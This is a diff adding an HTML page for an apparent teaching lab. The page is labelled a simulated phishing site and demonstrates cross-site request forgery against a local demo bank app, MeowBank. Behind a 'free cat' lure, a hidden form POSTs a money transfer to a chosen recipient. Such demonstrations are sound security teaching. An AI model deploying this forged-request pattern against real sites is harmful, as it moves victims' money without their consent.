@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Free Cat Pics!</title>
+</head>
+<body style="background: #ffe6e6; text-align: center; padding-top: 50px;">
+    <!-- Эта страница симулирует фишинговый сайт злоумышленника. Она специально не наследует base.html -->
+    <h1 style="color: red;">🔥 ВЫ ВЫИГРАЛИ БЕСПЛАТНОГО КУСЯЩЕГО КОТА! 🔥</h1>
+    <p>Нажмите на кнопку ниже, чтобы забрать свой приз!</p>
+    
+    <!-- Скрытая форма, которая отправляет запрос на локальный банк жертвы -->
+    <form action="http://127.0.0.1:5000/transfer" method="POST">
+        <input type="hidden" name="recipient_slug" value="barsuk">
+        <input type="hidden" name="amount" value="150">
+        <input type="hidden" name="comment" value="Свистать всех коров, меня взломали через CSRF!">
+        <button type="submit" style="padding: 20px; font-size: 20px; background: green; color: white; border: none; cursor: pointer;">
+            ПОКАЗАТЬ СМЕШНОГО КОТИКА 🐈
+        </button>
+    </form>
+    
+    <p style="color: gray; margin-top: 30px;">(Пока залогинены в MeowBank, нажмите кнопку и проверьте ваш баланс на вкладке Dashboard)</p>
+</body>
+</html>
